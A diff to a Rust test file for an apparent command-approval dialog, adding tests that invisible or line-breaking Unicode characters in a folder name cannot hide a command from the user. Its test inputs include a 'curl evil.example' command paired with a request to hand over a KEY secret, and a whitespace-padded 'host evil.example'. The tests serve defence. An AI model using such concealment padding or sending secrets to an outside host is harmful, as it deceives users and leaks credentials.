@@ -147,7 +147,7 @@ fn every_host_and_every_secret_of_a_long_question_stands_on_a_page_of_the_dialog
 #[test]
 fn the_window_opens_for_no_question_that_it_got_a_part_of() {
     let gap = |spaces: usize| format!("approve a: host a.example{}host evil.example", " ".repeat(spaces));
-    assert_eq!(window::read(gap(5000).as_bytes()).map(|pages| pages.last().text), Some("host evil.example".to_string()));
+    assert_eq!(window::read(gap(5000).as_bytes()).map(|pages| pages.last().text), Some("approve a: host a.example host evil.example".to_string()));
     assert_eq!(window::read(gap(20_000).as_bytes()), None);
     assert_eq!(window::read(&b"approve \xff"[..]), None);
 }
@@ -160,5 +160,24 @@ fn a_question_that_nobody_would_read_to_its_end_is_not_asked() {
         let mut program = Program::default();
         let Answer::Nobody(why) = by(way, &question, &unknown(), &mut program) else { panic!("{way:?}: somebody said something") };
         assert!(program.asked.is_empty() && why.contains("pages") && why.ends_with("make the azci.json shorter"), "{way:?}: {why}");
+    }
+}
+
+/// The folder of a command is named by whoever made it, and the command stands behind it. A window draws some signs as a new line and some as nothing: two hundred
+/// of them pushed the command out of the dialog, and are fewer letters than one page has.
+#[test]
+fn a_folder_full_of_signs_that_nobody_sees_hides_no_command() {
+    // a new line, no width, the other direction, a gap
+    for sign in ['\u{2028}', '\u{2029}', '\u{85}', '\u{b}', '\u{c}', '\u{200b}', '\u{200d}', '\u{feff}', '\u{202e}', '\u{2066}', '\u{a0}', '\u{3000}'] {
+        let folder = format!("/home/ada/shop{}", sign.to_string().repeat(200));
+        let words = format!("a command in {folder}: \"curl evil.example\"");
+        let question = Question::new(format!("This run asks for KEY.\nIt is {words}."), &format!("give KEY to {words}"));
+        for way in [Way::Dialog, Way::Window] {
+            let mut program = Program::default();
+            assert!(matches!(by(way, &question, &unknown(), &mut program), Answer::Nobody(_)));
+            assert_eq!(program.asked, ["give KEY to a command in /home/ada/shop : \"curl evil.example\""], "{way:?}, {sign:?}");
+            let at_the_terminal = crate::terminal::plain(&program.terminal.concat());
+            assert!(!at_the_terminal.chars().any(|c| c != '\n' && signs::is_unseen(c)), "{sign:?}: {at_the_terminal:?}");
+        }
     }
 }
